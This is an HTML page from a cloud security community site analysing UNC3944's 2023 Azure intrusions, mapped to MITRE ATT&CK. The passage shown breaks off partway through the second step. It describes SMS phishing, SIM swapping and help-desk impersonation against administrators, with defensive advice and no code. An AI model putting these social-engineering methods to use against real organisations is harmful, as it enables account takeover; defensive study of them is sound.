@@ -1,0 +1,691 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="robots" content="index, follow, max-snippet:-1, max-image-preview:large">
+    <meta name="description" content="Mandiant reported in May 2023 that UNC3944 took over Azure administrator accounts, often with SIM swaps, and got a command prompt in VMs via Serial Console.">
+    <meta name="author" content="Cloud Security Office Hours">
+    <meta name="keywords" content="UNC3944 / Azure Serial Console 2023, breach analysis, kill chain, MITRE ATT&amp;CK, cloud security incident, post-mortem, 2023, UNC3944, Scattered Spider, Azure Serial Console, Special Administration Console, sacsess.exe, Azure VM extensions, VMAccess, CollectGuestLogs, SIM swap, SMS phishing, help desk, SMS multi-factor authentication, Azure administrator, Virtual Machine Contributor, remote administration tools, PowerShell, reverse SSH tunnel, Remote Desktop, Mandiant">
+    <title>UNC3944 / Azure Serial Console 2023 Breach Kill Chain - CSOH</title>
+
+    <link rel="canonical" href="https://csoh.org/breaches/unc3944-azure-serial-console.html">
+    <link rel="alternate" hreflang="en-US" href="https://csoh.org/breaches/unc3944-azure-serial-console.html">
+    <link rel="alternate" hreflang="x-default" href="https://csoh.org/breaches/unc3944-azure-serial-console.html">
+    <link rel="alternate" type="application/rss+xml" title="CSOH Cloud Security News" href="/feed.xml">
+    <link rel="icon" type="image/png" href="/favicon.png">
+    <meta name="theme-color" content="#2c3e50">
+    <meta name="apple-mobile-web-app-title" content="CSOH">
+
+    <meta property="og:title" content="UNC3944 / Azure Serial Console 2023 Breach Kill Chain">
+    <meta property="og:description" content="On May 16, 2023 Mandiant described how a financially motivated group it calls UNC3944 worked inside Azure. Its common way in was a phishing text to a privileged user, a SIM swap, and a help desk tricked into sending a reset code by SMS. With a highly privileged account it used VM extensions to look around, then opened a command prompt inside virtual machines through the Azure Serial Console. It often installed several remote administration tools, and it set up a reverse SSH tunnel for Remote Desktop. The account is a composite from one vendor: no victim is named, and no data theft or outage is tied to these cases.">
+    <meta property="og:site_name" content="Cloud Security Office Hours">
+    <meta property="og:locale" content="en_US">
+    <meta property="og:type" content="article">
+    <meta property="article:published_time" content="2027-01-01">
+    <meta property="article:modified_time" content="2027-01-01">
+    <meta property="article:author" content="Cloud Security Office Hours">
+    <meta property="article:section" content="Breach Kill Chains">
+    <meta property="article:tag" content="UNC3944 / Azure Serial Console 2023">
+    <meta property="article:tag" content="breach analysis">
+    <meta property="article:tag" content="kill chain">
+    <meta property="article:tag" content="MITRE ATT&amp;CK">
+    <meta property="article:tag" content="cloud security incident">
+    <meta property="article:tag" content="post-mortem">
+    <meta property="article:tag" content="2023">
+    <meta property="article:tag" content="UNC3944">
+    <meta property="article:tag" content="Azure Serial Console">
+    <meta property="article:tag" content="Azure VM extensions">
+    <meta property="article:tag" content="SIM swap">
+    <meta property="article:tag" content="SMS phishing">
+    <meta property="article:tag" content="help desk">
+    <meta property="article:tag" content="multi-factor authentication">
+    <meta property="article:tag" content="reverse SSH tunnel">
+    <meta property="article:tag" content="Remote Desktop">
+    <meta property="article:tag" content="Mandiant">
+    <meta property="og:url" content="https://csoh.org/breaches/unc3944-azure-serial-console.html">
+    <meta property="og:image" content="https://csoh.org/img/og/breaches/unc3944-azure-serial-console.jpg">
+    <meta name="twitter:card" content="summary_large_image">
+    <meta name="twitter:title" content="UNC3944 / Azure Serial Console 2023 Breach Kill Chain">
+    <meta name="twitter:description" content="On May 16, 2023 Mandiant described how a financially motivated group it calls UNC3944 worked inside Azure. Its common way in was a phishing text to a privileged user, a SIM swap, and a help desk tricked into sending a reset code by SMS. With a highly privileged account it used VM extensions to look around, then opened a command prompt inside virtual machines through the Azure Serial Console. It often installed several remote administration tools, and it set up a reverse SSH tunnel for Remote Desktop. The account is a composite from one vendor: no victim is named, and no data theft or outage is tied to these cases.">
+    <meta name="twitter:image" content="https://csoh.org/img/og/breaches/unc3944-azure-serial-console.jpg">
+    <link rel="preconnect" href="https://csoh.kit.com" crossorigin>
+    <link rel="preconnect" href="https://github.com" crossorigin>
+    <link rel="dns-prefetch" href="https://github.com">
+    <link rel="dns-prefetch" href="https://buymeacoffee.com">
+    <link rel="dns-prefetch" href="https://img.youtube.com">
+
+    <script defer src="/theme.js?v=86e5567e" integrity="sha384-cZ16bP0Ft6mGnA0PITmXJ4RzSrKplKNa7sxasHtCF7PhgE7Cm8IqiS1RQsgWm/SX"></script>
+    <link rel="preload" href="/style.css?v=f3561f07" as="style"
+        integrity="sha384-qTJ79p+EKC0HAD6dErG15lfDTvoNdescyr30CWrxm/KO6vjWyncy8CwDEunQG2AM">
+    <link rel="stylesheet" href="/style.css?v=f3561f07"
+        integrity="sha384-qTJ79p+EKC0HAD6dErG15lfDTvoNdescyr30CWrxm/KO6vjWyncy8CwDEunQG2AM">
+    <link rel="stylesheet" href="/breach-timeline.css?v=ce1bdc5a" integrity="sha384-I4KUv5rI/OOwI2yckUekCUUkMwGmpAG2rB7cNBfuaBSc2Tw9gDvxvVZAqqXJXpco">
+
+    <script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@type": "NewsArticle",
+  "headline": "UNC3944 / Azure Serial Console - Administrators Phished by Text Message → SIM Swap and a Reset Code From the Help Desk → Azure Tenant Access → VM Extensions Used to Look Around → Command Prompt Through the Serial Console → Remote Tools and a Reverse SSH Tunnel",
+  "description": "Mandiant reported in May 2023 that UNC3944 took over Azure administrator accounts, often with SIM swaps, and got a command prompt in VMs via Serial Console.",
+  "author": {
+    "@type": "Organization",
+    "name": "Cloud Security Office Hours",
+    "url": "https://csoh.org/"
+  },
+  "publisher": {
+    "@type": "Organization",
+    "name": "Cloud Security Office Hours",
+    "logo": {
+      "@type": "ImageObject",
+      "url": "https://csoh.org/banner.png"
+    }
+  },
+  "datePublished": "2027-01-01",
+  "dateModified": "2027-01-01",
+  "mainEntityOfPage": "https://csoh.org/breaches/unc3944-azure-serial-console.html",
+  "speakable": {
+    "@type": "SpeakableSpecification",
+    "cssSelector": [
+      "h1",
+      "main p:first-of-type"
+    ]
+  },
+  "image": "https://csoh.org/banner.png",
+  "articleSection": "Cloud Security Breach Analysis",
+  "about": {
+    "@type": "Event",
+    "name": "UNC3944's abuse of the Azure Serial Console, seen by Mandiant in 2022 and reported in May 2023",
+    "description": "In 2022 Mandiant identified attacker activity in Microsoft Azure that it attributed to UNC3944, and it published its account on May 16, 2023. It says the group often used compromised administrator accounts, and that a common tactic was SMS phishing of privileged users, SIM swapping, and impersonating the user so that a help desk would send a multi-factor reset code by SMS. With a highly privileged Azure account the attacker used VM extensions for reconnaissance and the Azure Serial Console to get an administrative command prompt inside virtual machines. It often deployed several commercial remote administration tools with PowerShell, and it set up a reverse SSH tunnel that carried Remote Desktop. Mandiant saw similar attack paths at more than one organization. It names no victim and ties no stolen data, ransom or outage to this activity."
+  },
+  "mentions": [
+    {
+      "@type": "Organization",
+      "name": "Mandiant"
+    },
+    {
+      "@type": "Organization",
+      "name": "Microsoft"
+    },
+    {
+      "@type": "Organization",
+      "name": "UNC3944"
+    },
+    {
+      "@type": "Thing",
+      "name": "Azure Serial Console"
+    },
+    {
+      "@type": "Thing",
+      "name": "Azure Virtual Machines"
+    },
+    {
+      "@type": "Thing",
+      "name": "Microsoft Entra ID"
+    },
+    {
+      "@type": "Organization",
+      "name": "MITRE"
+    }
+  ]
+}
+    </script>
+    <script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@type": "BreadcrumbList",
+  "itemListElement": [
+    {
+      "@type": "ListItem",
+      "position": 1,
+      "name": "Home",
+      "item": "https://csoh.org/"
+    },
+    {
+      "@type": "ListItem",
+      "position": 2,
+      "name": "Breach Kill Chains",
+      "item": "https://csoh.org/breach-timeline.html"
+    },
+    {
+      "@type": "ListItem",
+      "position": 3,
+      "name": "UNC3944 / Azure Serial Console 2023",
+      "item": "https://csoh.org/breaches/unc3944-azure-serial-console.html"
+    }
+  ]
+}
+    </script>
+  <noscript><link rel="stylesheet" href="/noscript.css?v=4592ba4a" integrity="sha384-5vbHHn82qoUMZ/z6znApKLHI0SsKaaCRd3vPTP04ArZdsy0xdeYHV5fG9rENlKyy"></noscript>
+</head>
+
+<body class="js-enabled">
+    <a href="#main-content" class="skip-link">Skip to main content</a>
+
+    <header>
+        <div class="header-content">
+            <div class="logo">
+                <a href="/" class="logo-link">
+                    <svg class="logo-mark" viewBox="0 0 32 32" width="32" height="32" role="img" aria-label="CSOH logo"><defs><linearGradient id="lm-cloud" x1="0" y1="0" x2="1" y2="1"><stop offset="0%" stop-color="#7dd3fc"/><stop offset="100%" stop-color="#0284c7"/></linearGradient></defs><path d="M7 19 a4 4 0 0 1 4-4 a6 6 0 0 1 11 0 a3.5 3.5 0 0 1 3.5 3.5 a3.5 3.5 0 0 1 -3.5 3.5 H8 a3.5 3.5 0 0 1 -1-7 z" fill="url(#lm-cloud)"/><path d="M11 13 L21 13 L21 18 a5 5.5 0 0 1 -5 5 a5 5.5 0 0 1 -5 -5 z" fill="#f59e0b"/><path d="M13.5 16.7 L15.3 18.4 L18.6 15" stroke="#fff" stroke-width="1.5" fill="none" stroke-linecap="round" stroke-linejoin="round"/></svg>
+                    <div class="logo-title">CSOH</div>
+                </a>
+                <p>Cloud Security Office Hours</p>
+            </div>
+            <a href="https://csoh.kit.com/39feb4f397" class="nav-cta nav-cta--mobile" target="_blank" rel="noopener noreferrer"><span class="nav-cta__lead">Get the </span>Zoom link</a>
+            <button class="hamburger" aria-label="Toggle navigation" aria-controls="site-nav" aria-expanded="false">☰</button>
+            <button class="theme-toggle" aria-label="Switch to dark mode" data-theme-icon="dark"><svg class="theme-icon-moon" viewBox="0 0 24 24" width="18" height="18" aria-hidden="true" focusable="false"><path fill="currentColor" d="M17.5 14.2A7.2 7.2 0 0 1 9.8 6.5 7.5 7.5 0 1 0 17.5 14.2z"/></svg><svg class="theme-icon-sun" viewBox="0 0 24 24" width="18" height="18" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="4.2" fill="currentColor"/><path fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" d="M12 2.5v2.2M12 19.3v2.2M2.5 12h2.2M19.3 12h2.2M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M5.1 18.9l1.6-1.6M17.3 6.7l1.6-1.6"/></svg></button>
+            <nav id="site-nav" aria-label="Main">
+                <ul>
+                    <li class="has-dropdown has-mega">
+                      <button class="dropdown-toggle" aria-expanded="false" aria-haspopup="true">Learn <span class="caret" aria-hidden="true">▾</span></button>
+                      <div class="dropdown-menu mega-menu mega-3col">
+                        <div class="mega-col">
+                          <span class="mega-heading">Foundations</span>
+                          <ul>
+                            <li><a href="../what-is-cloud-security.html">What is Cloud Security?</a></li>
+                            <li><a href="../shared-responsibility-model.html">Shared Responsibility</a></li>
+                            <li><a href="../cspm-vs-cnapp.html">CSPM vs CNAPP</a></li>
+                            <li><a href="../cloud-security-best-practices.html">Best Practices</a></li>
+                            <li><a href="../vendor-landscape.html">Vendor Landscape</a></li>
+                            <li><a href="../glossary.html">Glossary</a></li>
+                            <li><a href="../faq.html">FAQ</a></li>
+                          </ul>
+                        </div>
+                        <div class="mega-col">
+                          <span class="mega-heading">By Cloud</span>
+                          <ul>
+                            <li><a href="../aws-security.html">AWS Security</a></li>
+                            <li><a href="../azure-security.html">Azure Security</a></li>
+                            <li><a href="../gcp-security.html">GCP Security</a></li>
+                            <li><a href="../cloud-security-comparison.html">AWS vs Azure vs GCP</a></li>
+                          </ul>
+                        </div>
+                        <div class="mega-col">
+                          <span class="mega-heading">The subject</span>
+                          <ul>
+                            <li class="mega-featured"><a href="../learning-path.html">Learning Path<span class="mega-tag">New to this, or changing careers</span></a></li>
+                            <li class="mega-featured"><a href="../cloud-security-for-solo-builders.html">Solo Builder Path<span class="mega-tag">Building your own product</span></a></li>
+                            <li class="mega-featured"><a href="../cloud-security-how-to.html">How-To Guides<span class="mega-tag">OPA &middot; regex &middot; jq &middot; Sigma</span></a></li>
+                            <li><a href="../iam.html">IAM &amp; identity</a></li>
+                            <li><a href="../topics.html#workloads">Workloads</a></li>
+                            <li><a href="../topics.html#detect-respond">Detection &amp; response</a></li>
+                            <li><a href="../cloud-logging.html">Logging &amp; telemetry</a></li>
+                            <li><a href="../working-a-finding.html">Working a finding</a></li>
+                            <li><a href="../software-supply-chain.html">Software supply chain</a></li>
+                          </ul>
+                        </div>
+                        <a class="mega-all" href="../topics.html">Browse every topic <span class="mega-all-arrow" aria-hidden="true">&rarr;</span></a>
+                      </div>
+                    </li>
+                    <li class="has-dropdown">
+                      <button class="dropdown-toggle" aria-expanded="false" aria-haspopup="true">Resources <span class="caret" aria-hidden="true">▾</span></button>
+                      <ul class="dropdown-menu">
+                        <li><a href="../resources.html">Browse All Resources</a></li>
+                        <li><a href="../resources-security-tools.html">Security Tools</a></li>
+                        <li><a href="../resources-labs-training.html">Labs &amp; Training</a></li>
+                        <li><a href="../resources-certifications.html">Certifications</a></li>
+                        <li><a href="../ctfs.html">CTF Challenges</a></li>
+                        <li><a href="../resources-ai-security.html">AI Security</a></li>
+                        <li><a href="../resources-job-search.html">Job Search</a></li>
+                        <li><a href="../resources-newsletters.html">Newsletters</a></li>
+                        <li><a href="../resources-github-projects.html">GitHub Projects</a></li>
+                        <li><a href="../cloud-security-reading-list.html">Reading List</a></li>
+                        <li><a href="../chat-resources.html">Chat Resources</a></li>
+                        <li><a href="../contribute-resources.html">Add a Resource</a></li>
+                      </ul>
+                    </li>
+                    <li class="has-dropdown">
+                      <button class="dropdown-toggle active" aria-expanded="false" aria-haspopup="true">Threat Intel <span class="caret" aria-hidden="true">▾</span></button>
+                      <ul class="dropdown-menu">
+                        <li><a href="../news.html">News</a></li>
+                        <li><a href="../threat-research.html">Threat Research</a></li>
+                        <li><a href="../breach-timeline.html" aria-current="page">Breach Kill Chains</a></li>
+                        <li><a href="../breach-kill-chain-index.html">Kill Chain Index</a></li>
+                        <li><a href="../breach-kill-chain-decks.html">Kill Chain Slide Decks</a></li>
+                        <li><a href="../cloud-breach-year-in-review.html">Year in Review</a></li>
+                      </ul>
+                    </li>
+                    <li class="has-dropdown has-mega">
+                      <button class="dropdown-toggle" aria-expanded="false" aria-haspopup="true">Careers <span class="caret" aria-hidden="true">▾</span></button>
+                      <div class="dropdown-menu mega-menu mega-3col">
+                        <div class="mega-col">
+                          <span class="mega-heading">Getting Started</span>
+                          <ul>
+                            <li><a href="../breaking-into-cloud-security.html">Breaking In</a></li>
+                            <li><a href="../learning-path.html">Learning Path</a></li>
+                            <li><a href="../cloud-security-certifications.html">Certifications</a></li>
+                            <li><a href="../cloud-security-degree-programs.html">Degree Programs</a></li>
+                            <li><a href="../cloud-security-home-lab.html">Home Lab</a></li>
+                            <li><a href="../cloud-security-portfolio-projects.html">Portfolio Projects</a></li>
+                            <li><a href="../cloud-security-reading-list.html">Reading List</a></li>
+                            <li><a href="../cloud-security-interview-questions.html">Interview Questions</a></li>
+                            <li><a href="../cloud-security-resume-guide.html">Resume Guide</a></li>
+                            <li><a href="../mentorship.html">Mentorship</a></li>
+                          </ul>
+                        </div>
+                        <div class="mega-col">
+                          <span class="mega-heading">Engineering Roles</span>
+                          <ul>
+                            <li><a href="../cloud-security-engineer.html">Cloud Security Engineer</a></li>
+                            <li><a href="../cloud-security-architect.html">Security Architect</a></li>
+                            <li><a href="../cloud-security-platform-engineer.html">Platform / Security SRE</a></li>
+                            <li><a href="../cloud-security-appsec-engineer.html">AppSec / IaC Engineer</a></li>
+                            <li><a href="../cloud-security-cnapp-analyst.html">CSPM / CNAPP Analyst</a></li>
+                            <li><a href="../cloud-security-iam-architect.html">IAM / Identity Architect</a></li>
+                            <li><a href="../cloud-security-ai-security-engineer.html">AI Security Engineer</a></li>
+                            <li><a href="../cloud-security-leader.html">Security Leader / Manager</a></li>
+                          </ul>
+                        </div>
+                        <div class="mega-col">
+                          <span class="mega-heading">Specialist &amp; Field Roles</span>
+                          <ul>
+                            <li><a href="../cloud-security-detection-engineer.html">Detection Engineer</a></li>
+                            <li><a href="../cloud-security-soc-analyst.html">SOC Analyst</a></li>
+                            <li><a href="../cloud-security-incident-responder.html">Incident Responder (DFIR)</a></li>
+                            <li><a href="../cloud-security-penetration-tester.html">Penetration Tester / Red Team</a></li>
+                            <li><a href="../cloud-security-grc-engineer.html">GRC / Compliance Engineer</a></li>
+                            <li><a href="../cloud-security-sales-engineer.html">Sales Engineer</a></li>
+                            <li><a href="../cloud-security-customer-success-engineer.html">Customer Success Engineer</a></li>
+                          </ul>
+                        </div>
+                        <a class="mega-all" href="../cloud-security-careers.html">All career guides <span class="mega-all-arrow" aria-hidden="true">&rarr;</span></a>
+                      </div>
+                    </li>
+                    <li class="has-dropdown has-mega">
+                      <button class="dropdown-toggle" aria-expanded="false" aria-haspopup="true">Community <span class="caret" aria-hidden="true">▾</span></button>
+                      <div class="dropdown-menu mega-menu mega-4col">
+                        <div class="mega-col">
+                          <span class="mega-heading">Live</span>
+                          <ul>
+                            <li><a href="../sessions.html">Friday Zoom Sessions</a></li>
+                            <li><a href="../calendar.html">Calendar</a></li>
+                            <li><a href="../community.html">Community &amp; Signal</a></li>
+                            <li><a href="../conferences.html">Conferences</a></li>
+                            <li><a href="../present.html">Present at CSOH</a></li>
+                          </ul>
+                        </div>
+                        <div class="mega-col">
+                          <span class="mega-heading">Archive</span>
+                          <ul>
+                            <li><a href="../meetings.html">Meeting Recaps</a></li>
+                            <li><a href="../presentations.html">Presentations</a></li>
+                            <li><a href="../speakers.html">Guest Speakers</a></li>
+                          </ul>
+                        </div>
+                        <div class="mega-col">
+                          <span class="mega-heading">Session Digests</span>
+                          <ul>
+                            <li class="mega-featured"><a href="../what-practitioners-think.html">What Practitioners Think<span class="mega-tag">All the session digests</span></a></li>
+                            <li><a href="../what-practitioners-think-about-ai-security.html">AI Security</a></li>
+                            <li><a href="../what-breaking-into-cloud-security-really-takes.html">Breaking In</a></li>
+                            <li><a href="../what-practitioners-think-about-vulnerability-management.html">Vulnerability Management</a></li>
+                            <li><a href="../what-practitioners-think-about-supply-chain-security.html">Supply Chain</a></li>
+                            <li><a href="../what-practitioners-think-about-security-regulation.html">Regulation</a></li>
+                            <li><a href="../what-practitioners-think-about-security-conferences.html">Attending Conferences</a></li>
+                            <li><a href="../what-practitioners-think-about-human-risk.html">Human Risk</a></li>
+                            <li><a href="../what-practitioners-think-about-identity.html">Identity &amp; Passwords</a></li>
+                          </ul>
+                        </div>
+                        <div class="mega-col">
+                          <span class="mega-heading">Connect</span>
+                          <ul>
+                            <li><a href="mailto:admin@csoh.org">Contact</a></li>
+                            <li><a href="https://csoh.kit.com/39feb4f397" target="_blank" rel="noopener noreferrer">Mailing List</a></li>
+                            <li><a href="https://github.com/CloudSecurityOfficeHours/csoh.org" target="_blank" rel="noopener noreferrer">GitHub</a></li>
+                            <li><a href="../cloud-deployment.html">How We Deploy</a></li>
+                            <li><a href="../how-csoh-org-is-secured.html">How We Secure It</a></li>
+                            <li><a href="../whats-new.html">What's New</a></li>
+                            <li><a href="../rss.html">RSS Feed</a></li>
+                            <li><a href="../contribute.html">Contribute</a></li>
+                          </ul>
+                        </div>
+                      </div>
+                    </li>
+                    <li class="nav-coffee-item"><a href="https://buymeacoffee.com/csoh" class="nav-coffee" target="_blank" rel="noopener noreferrer" title="Support CSOH on Buy Me a Coffee" aria-label="Support CSOH on Buy Me a Coffee"><span class="nav-coffee-icon" aria-hidden="true"><svg class="nav-icon" viewBox="0 0 16 16" width="16" height="16" fill="none" stroke="currentColor" stroke-width="1.4" stroke-linecap="round" stroke-linejoin="round" focusable="false"><path d="M2.8 6.2h8.4v3.4a3.6 3.6 0 0 1-3.6 3.6H6.4a3.6 3.6 0 0 1-3.6-3.6z"/><path d="M11.2 7.3h1.3a1.75 1.75 0 0 1 0 3.5h-1.3"/><path d="M5.6 2.2v1.7M8.4 2.2v1.7"/></svg></span> <span class="nav-coffee-label">Support</span></a></li>
+                    <li class="nav-cta-item"><a href="https://csoh.kit.com/39feb4f397" class="nav-cta" target="_blank" rel="noopener noreferrer">Get the Zoom link →</a></li>
+                </ul>
+            </nav>
+        </div>
+    </header>
+
+    <nav class="breadcrumb-nav" aria-label="Breadcrumb">
+        <ol>
+            <li><a href="../index.html">Home</a></li>
+            <li><a href="../breach-timeline.html">Breach Kill Chains</a></li>
+            <li><span aria-current="page">UNC3944 / Azure Serial Console 2023</span></li>
+        </ol>
+    </nav>
+
+    <section class="hero hero--compact">
+        <picture><source srcset="../banner.webp" type="image/webp"><img src="../banner.png" alt="Cloud Security Office Hours Banner" width="1200" height="400" class="hero-img" decoding="async" loading="eager"></picture>
+        <h1>UNC3944 / Azure Serial Console 2023</h1>
+        <p>Step-by-step <a class="glossary-link" href="../glossary.html#term-kill-chain">kill chain</a> mapped to <a class="glossary-link" href="../glossary.html#term-mitre-att-ck">MITRE ATT&amp;CK</a> Cloud, sourced from official post-mortems and primary technical analyses.</p>
+    </section>
+
+    <main class="kc-main kc-page" id="main-content">
+<div class="incident-panel active" role="article" id="unc3944-azure-serial-console">
+
+  <div class="inc-header">
+    <div class="inc-meta">
+      <span class="inc-year">Reported May 2023</span>
+      <span class="sev-badge sev-critical">Critical</span>
+      <span class="prov-tag prov-azure">Azure</span>
+    </div>
+    <nav class="reading-level" aria-label="Reading level">
+      <span class="reading-level-label">Reading level</span>
+      <span class="reading-level-opts">
+        <a class="reading-level-opt" href="beginner/unc3944-azure-serial-console.html">Beginner</a>
+        <a class="reading-level-opt" href="unc3944-azure-serial-console.html" aria-current="page">Technical</a>
+      </span>
+      <span class="reading-level-hint">New to cloud security? The beginner version explains every term.</span>
+    </nav>
+    <h2 class="inc-title">UNC3944 / Azure Serial Console - Administrators Phished by Text Message &rarr; SIM Swap and a Reset Code From the Help Desk &rarr; Azure Tenant Access &rarr; VM Extensions Used to Look Around &rarr; Command Prompt Through the Serial Console &rarr; Remote Tools and a Reverse SSH Tunnel</h2>
+    <p class="inc-summary">On May 16, 2023 Mandiant described how a financially motivated group it calls UNC3944 had been working inside Microsoft Azure. The group's common way in was to send <a class="glossary-link" href="../glossary.html#term-phishing">phishing</a> text messages to privileged users, move a user's phone number to a SIM it held, and pose as that user so that a help desk would send a reset code by text. With a highly privileged Azure account it used Azure's own VM features to look around. Then it opened a command prompt inside virtual machines through the Azure Serial Console, a troubleshooting tool that does not use the machine's network connection.</p>
+    <p class="inc-summary"><strong>Every technical detail of the attack on this page comes from one vendor, Mandiant, and it is a composite of a group's method, not the story of one company.</strong> Mandiant first identified the activity in 2022 and saw similar attack paths "at multiple organizations over time". It names none of them and gives no count. Some of its evidence comes from single machines and some describes what the group often does. Each step below says which.</p>
+    <p class="inc-summary">Mandiant also published one example timeline, with no dates or durations. Its order is a suspicious sign-in, a <a class="glossary-link" href="../glossary.html#term-sim-swap">SIM swap</a>, a Duo passcode sent by text, the Azure portal, access to the target VM through VM extensions, a sign-in to that VM, and the first remote access tool.</p>
+    <p class="inc-summary"><strong>No impact has been published.</strong> Mandiant says the group in general has been seen changing and stealing victims' data, and in September 2023 it described theft through Azure Data Factory without tying it to the cases on this page. It ties no stolen data, ransom demand or outage to these Azure cases, so this chain has no impact step.</p>
+    <p class="inc-summary">UNC3944 overlaps with the group others call Scattered Spider. Mandiant and Microsoft both describe an overlap, while an advisory from <a class="glossary-link" href="../glossary.html#term-cisa">CISA</a>, the FBI and partner agencies treats the names as one group. News reports and the UK's National Crime Agency describe prison sentences in the <a href="https://www.securityweek.com/last-of-five-defendants-sentenced-in-us-scattered-spider-hacking-case" target="_blank" rel="noopener noreferrer">United States</a> and the <a href="https://www.nationalcrimeagency.gov.uk/news/two-sentenced-for-hacking-transport-for-london-in-uk-s-biggest-ever-cyber-crime-case" target="_blank" rel="noopener noreferrer">United Kingdom</a> for people linked to Scattered Spider, and we found nothing that connects any case to this activity.</p>
+    <p class="inc-summary">Three related chains help place this one. <a href="scattered-spider-mgm.html">Scattered Spider / MGM</a> follows an attack on one named company that ended in ransomware. In <a href="0ktapus-twilio.html">0ktapus / Twilio</a> staff typed their one-time codes into a fake sign-in page, while here the phone number itself was taken. <a href="storm-2949-entra-sspr.html">Storm-2949</a>, which Microsoft tracks under its own name, also went from an Azure account into virtual machines, by creating an administrator account with one of the extensions described in step 04.</p>
+    <div class="inc-stats">
+      <div class="inc-stat"><strong>2022</strong> is when Mandiant identified the activity. It published on May 16, 2023</div>
+      <div class="inc-stat"><strong>No victim named</strong>, and no count of organizations, machines or stolen records</div>
+      <div class="inc-stat"><strong>Type 2</strong> is the Windows logon type a serial console session leaves, where Remote Desktop often leaves type 10</div>
+      <div class="inc-stat"><strong><a class="glossary-link" href="../glossary.html#term-threat-actor">Threat actor</a>:</strong> UNC3944, Mandiant's name for a financially motivated group that overlaps with Scattered Spider</div>
+    </div>
+    <a class="pm-link" href="https://cloud.google.com/blog/topics/threat-intelligence/sim-swapping-abuse-azure-serial" target="_blank" rel="noopener">📄 Mandiant: SIM Swapping and Abuse of the Microsoft Azure Serial Console ↗</a>
+    <a class="pm-link" href="https://www.microsoft.com/en-us/msrc/blog/2023/08/azure-serial-console-attack-and-defense-part-1" target="_blank" rel="noopener">📄 Microsoft: Azure Serial Console Attack and Defense, Part 1 ↗</a>
+  </div>
+
+  <!-- page-finder -->
+  <div class="page-finder" role="search">
+      <label for="page-finder-input" class="visually-hidden"><span class="no-glossary">Find on this page</span></label>
+      <div class="search-wrapper">
+          <input type="search" class="page-finder-input" id="page-finder-input" placeholder="Find on this page" autocomplete="off" spellcheck="false" enterkeyhint="search">
+      </div>
+      <p class="page-finder-status"><span class="page-finder-count" role="status"></span> <button type="button" class="page-finder-step page-finder-prev is-hidden" aria-label="Previous match" title="Previous match (Shift+Enter)"><span aria-hidden="true">&uarr;</span></button> <button type="button" class="page-finder-step page-finder-next is-hidden" aria-label="Next match" title="Next match (Enter)"><span aria-hidden="true">&darr;</span></button></p>
+  </div>
+  <!-- /page-finder -->
+  <div class="kill-chain">
+
+    <div class="phase-lbl ph-init">📱 <a class="glossary-link" href="../glossary.html#term-initial-access">Initial Access</a>: Phishing by Text Message</div>
+    <div class="kc-step step-r">
+      <div class="step-num">01</div>
+      <div class="step-body">
+        <div class="step-hdr">
+          <div class="step-title">A common opening was a phishing text message sent to an administrator or another privileged user</div>
+          <a class="mt mt-ta" href="https://attack.mitre.org/techniques/T1566/003/" target="_blank" rel="noopener">T1566.003 - Phishing: Spearphishing via Service</a>
+        </div>
+        <p class="step-desc">Mandiant says the group often got in with the stolen <a class="glossary-link" href="../glossary.html#term-credentials">credentials</a> of administrators or other privileged accounts, and that text message phishing aimed at those users was a common tactic. Its diagram of the method starts with a text to the targeted administrator, after which the attacker has the administrator's credentials.</p>
+        <p class="step-desc">The target matters more than the trick. An ordinary employee's password opens that employee's mail and files. An Azure administrator's password, once the second factor is dealt with, opens the system that controls everyone else's machines.</p>
+        <p class="step-desc">This is a pattern and not a finding about every case. Mandiant does not publish a message, a fake sign-in page or a web address, and it does not say whether every intrusion began this way. ATT&amp;CK lists this group's SMS phishing in its Mobile matrix, as T1660. The tag on this step is the nearest one in the Enterprise matrix.</p>
+        <div class="step-code">
+          <span class="hl">Who was targeted:</span> administrators and other privileged users<br>
+          <span class="hl">How:</span> a phishing text message to the person's phone<br>
+          <span class="hl">How firm:</span> a common tactic, by Mandiant's account. Not stated for every case<br>
+          <span class="hl">Not public:</span> the message, how it collected the credentials, and who received it<br>
+          <span class="hl">Why it worked:</span> a password that can be given away was still half of an administrator's sign-in<br>
+          <span class="hl">Stop:</span> <a class="glossary-link" href="../glossary.html#term-phishing-resistant">phishing-resistant</a> sign-in for administrators, so that a captured password is not enough<br>
+          <span class="hl">Detect:</span> reports of odd text messages from staff with admin rights, handled the same day
+        </div>
+        <div class="step-tags"><span class="stag">SMS Phishing</span><span class="stag">Privileged Users</span><span class="stag">T1566.003</span></div>
+      </div>
+    </div>
+
+    <div class="phase-lbl ph-cred">📞 <a class="glossary-link" href="../glossary.html#term-credential-access">Credential Access</a>: The Phone Number Was Taken, Then the Code</div>
+    <div class="kc-step step-o">
+      <div class="step-num">02</div>
+      <div class="step-body">
+        <div class="step-hdr">
+          <div class="step-title">In the tactic Mandiant calls common, the attacker moved the user's phone number to another SIM and posed as the user so that a help desk would send a reset code by text</div>
+          <a class="mt mt-ta" href="https://attack.mitre.org/techniques/T1684/001/" target="_blank" rel="noopener">T1684.001 - Social Engineering: Impersonation</a>
+          <a class="mt mt-ca" href="https://attack.mitre.org/techniques/T1111/" target="_blank" rel="noopener">T1111 - Multi-Factor Authentication Interception</a>
+        </div>
+        <p class="step-desc">The stolen password was not enough where the account also asked for a second factor. Mandiant describes two moves that only work together. In a SIM swap, a phone number is moved to a SIM card that somebody else holds, and calls and texts for that number go to them. The attacker also impersonated the user to the help desk, so that an agent would send a <a class="glossary-link" href="../glossary.html#term-mfa">multi-factor</a> reset code by text. The help desk could send the code to the correct number and still deliver it to the attacker.</p>
+        <p class="step-desc">Mandiant's account puts the swap before the code arrived. Beyond that its text, its diagram and its example timeline do not show the same order, and the timeline does not mention a help desk. What prompted the Duo passcode in that example is not published.</p>
+        <p class="step-desc">Mandiant says it lacks the data to tell how the SIM swaps were done. It also does not say what the help desk asked, or whether the contact was a phone call. ATT&amp;CK lists SIM swapping for this group in its Mobile matrix, as T1451. The tags on this step are for the impersonation and for the intercepted code.</p>
+        <div class="step-code">
+          <span class="hl">Two halves:</span> the phone number, and a code sent to that number<br>
+          <span class="hl">Who was fooled:</span> a help desk agent, in the method Mandiant calls common<br>
+          <span class="hl">Example timeline:</span> SIM swap, then a Duo passcode sent by SMS<br>
